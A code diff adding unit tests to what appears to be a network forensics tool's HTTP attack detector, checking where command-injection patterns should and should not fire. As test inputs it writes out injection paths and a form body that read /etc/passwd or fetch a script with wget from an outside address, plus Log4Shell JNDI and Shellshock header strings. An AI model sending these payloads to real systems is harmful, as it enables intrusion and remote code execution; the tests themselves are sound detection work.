@@ -72,5 +72,59 @@ class TestAnAttackToolsNameInsideAnotherWord(unittest.TestCase):
                          [('CRITICAL', 'acunetix'), ('CRITICAL', 'nessus')])
 
 
+class TestACommandInjectionIsInWhatCarriesOne(unittest.TestCase):
+    """";id" and "|cat" were looked for in every header, so a cookie written
+    without a space after its semicolon was a CRITICAL command injection."""
+
+    AGENT = 'Mozilla/5.0 (X11; Linux x86_64)'
+
+    def attacks(self, path='/index.html', headers=(), body=b'', method='GET'):
+        lines = [f'{method} {path} HTTP/1.1', 'Host: shop.example', f'User-Agent: {self.AGENT}',
+                 *headers]
+        if body:
+            lines.append(f'Content-Length: {len(body)}')
+        f = forensics()
+        f.analyze_packet(tcp(PC, 50000, SITE, 80,
+                             ('\r\n'.join(lines) + '\r\n\r\n').encode() + body, server=80))
+        return [d['evidence']['matched'] for d in found(f, 'HTTP Attack Pattern')]
+
+    def test_a_cookie_is_not_a_shell_command(self):
+        self.assertEqual(self.attacks(headers=['Cookie: lang=en;id=42']), [])
+
+    def test_nor_are_other_headers(self):
+        self.assertEqual(self.attacks(headers=['X-Client: a;sh;b|id', 'Accept: text/x;ls',
+                                               'Referer: http://shop.example/list;cat=3']), [])
+
+    def test_in_the_target_it_still_is(self):
+        for path in ('/ping?host=127.0.0.1;cat+/etc/passwd', '/cgi-bin/status|id',
+                     '/diag.cgi?ip=;wget+http://203.0.113.9/x.sh'):
+            self.assertEqual(self.attacks(path), ['Command injection attempt'], path)
+
+    def test_and_in_a_form_posted_to_the_server(self):
+        """A form's fields are a query string in the body: how most device exploits
+        send theirs."""
+        form = ['Content-Type: application/x-www-form-urlencoded']
+        self.assertEqual(self.attacks('/apply.cgi', form, method='POST',
+                                      body=b'ping_ip=127.0.0.1;wget+http://203.0.113.9/x.sh'),
+                         ['Command injection attempt'])
+        self.assertEqual(self.attacks('/apply.cgi', form, method='POST',
+                                      body=b'ping_ip=192.168.10.1&count=4'), [])
+
+    def test_not_in_a_body_that_is_not_a_form(self):
+        """Escaped markup is full of semicolons before short words."""
+        soap = (b'<s:Body><u:SetMeta><Meta>&lt;id&gt;7&lt;/id&gt;&quot;cat&quot;&amp;id=4'
+                b'</Meta></u:SetMeta></s:Body>')
+        self.assertEqual(self.attacks('/upnp/control', ['Content-Type: text/xml; charset=utf-8'],
+                                      method='POST', body=soap), [])
+        self.assertEqual(self.attacks('/api', ['Content-Type: application/json'], method='POST',
+                                      body=b'{"style": "a{b:c;id:d}"}'), [])
+
+    def test_the_other_patterns_still_read_the_headers(self):
+        self.assertEqual(self.attacks(headers=['X-Api-Version: ${jndi:ldap://203.0.113.9/a}']),
+                         ['Log4Shell (CVE-2021-44228) exploit attempt'])
+        self.assertEqual(self.attacks(headers=['Referer: () { :; }; /bin/true']),
+                         ['Shellshock (CVE-2014-6271) exploit attempt'])
+
+
 if __name__ == '__main__':
     unittest.main()
